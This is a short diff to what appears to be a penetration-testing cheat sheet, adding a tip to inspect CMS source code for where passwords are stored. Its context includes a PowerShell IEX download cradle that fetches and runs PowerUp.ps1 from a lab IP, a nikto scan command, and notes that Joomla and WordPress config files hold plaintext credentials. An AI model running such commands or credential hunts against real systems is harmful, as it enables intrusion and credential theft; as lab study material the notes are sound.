@@ -243,6 +243,8 @@ IEX(New-Object Net.WebClient).downloadString('http://10.10.14.15:8000/PowerUp.ps
 ```sh
 nikto -h [target ip][optional: port] » Default is port 80
 ```
+* Make sure to examine the source code of the CMS in order to determine where passwords are stored.
+
 * Joomla, Wordpress, and other web dev apps often hold credentials in plain text in php files such as configuration.php
 
 * Drupal
